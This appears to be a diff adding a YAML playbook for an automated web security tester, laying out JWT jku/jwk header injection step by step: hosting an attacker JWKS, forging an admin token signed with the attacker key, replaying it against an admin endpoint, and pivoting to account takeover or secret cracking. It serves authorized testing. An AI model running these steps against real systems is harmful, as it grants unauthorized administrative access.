@@ -1,0 +1,113 @@
+schema_version: "1.1.0"
+id: jwt-jku-injection
+title: "JWT jku/jwk header injection (attacker-hosted JWKS)"
+summary: >
+  When the verifier fetches its signing key from a URL in the token's `jku`
+  header (or trusts an embedded `jwk`), an attacker hosts their own JWKS, points
+  `jku`/`jwk` at it, and signs a forged token with their matching private key.
+category: web-appsec
+tags: [jwt, auth, access-control, jku, jwk]
+
+target:
+  kind: web
+  base_url_var: TARGET_URL
+
+surface:
+  description: Applies when the verifier honors a jku URL or an embedded jwk in the token header.
+  required_signals:
+    - auth.jwt.present
+    - auth.jwt.header.jku
+    - auth.jwt.header.jwk
+
+variables:
+  - name: TARGET_URL
+    type: uri
+    external: true
+  - name: original_jwt
+    type: token
+    external: true
+    description: A valid token (captured, or handed off from jwt-kid-sqli).
+  - name: attacker_jwks_url
+    type: uri
+    external: true
+    description: URL where the attacker hosts their JWKS (e.g. a collaborator domain).
+  - name: attacker_kid
+    type: string
+    description: kid of the attacker key, matched between the hosted JWKS and the token header.
+  - name: forged_jwt
+    type: token
+
+workflow_start: host-jwks
+steps:
+  - id: host-jwks
+    intent: Generate an attacker RSA keypair and publish its public half as a JWKS at the attacker URL.
+    impact: read_only
+    consumes: [attacker_jwks_url]
+    captures:
+      - name: attacker_kid
+        from: derived
+    payloads:
+      - "PUBLISH {{attacker_jwks_url}} <- JWKS{kty:RSA, kid:{{attacker_kid}}, n, e from attacker public key}"
+    pivots:
+      on_success: [forge-jku]
+
+  - id: forge-jku
+    intent: Forge an admin token whose header points jku at the attacker JWKS (embedded jwk as a fallback variant), signed with the attacker private key.
+    impact: state_changing
+    consumes: [original_jwt, attacker_jwks_url, attacker_kid]
+    captures:
+      - name: forged_jwt
+        from: derived
+    payloads:
+      - '{{forged_jwt}} = RS256_sign(payload=mutate(decode({{original_jwt}}).payload, role="admin"), key=ATTACKER_PRIVATE_KEY, header={"alg":"RS256","kid":"{{attacker_kid}}","jku":"{{attacker_jwks_url}}"})'
+      - '{{forged_jwt}} = RS256_sign(payload=mutate(decode({{original_jwt}}).payload, role="admin"), key=ATTACKER_PRIVATE_KEY, header={"alg":"RS256","jwk":ATTACKER_PUBLIC_JWK})'
+    pivots:
+      on_success: [replay]
+
+  - id: replay
+    intent: Replay the forged token against an admin-only endpoint.
+    impact: state_changing
+    consumes: [forged_jwt]
+    payloads:
+      - "GET {{TARGET_URL}}/admin   Authorization: Bearer {{forged_jwt}}"
+    success_indicators:
+      - kind: http
+        status: 200
+        match: "admin|dashboard"
+        confidence: high
+      - kind: oast
+        channel: http
+        canary_var: attacker_jwks_url
+        timeout_ms: 30000
+        confidence: medium
+        note: A fetch of the attacker JWKS confirms the verifier honored the jku header.
+    pivots:
+      on_success: [done-positive]
+      on_failure: [done-negative]
+      handoffs:
+        - on: success
+          target_playbook: auth-admin-pivot
+          condition: "forged admin token accepted — operate across accounts as admin"
+          pass_vars:
+            forged_jwt: admin_token
+        - on: failure
+          target_playbook: jwt-weak-secret
+          condition: "jku/jwk not honored — fall back to offline secret cracking"
+          pass_vars:
+            original_jwt: original_jwt
+
+  - id: done-positive
+    intent: Terminal — attacker-hosted key accepted; forged token works.
+    impact: read_only
+  - id: done-negative
+    intent: Terminal — jku/jwk header not trusted.
+    impact: read_only
+
+verified_against:
+  provenance: authored_unverified
+  date: "2026-12-06"
+  source: "https://portswigger.net/web-security/jwt/jwt-header-parameter-injections"
+
+references:
+  - "https://portswigger.net/web-security/jwt/jwt-header-parameter-injections"
+  - "CWE-347: Improper Verification of Cryptographic Signature"
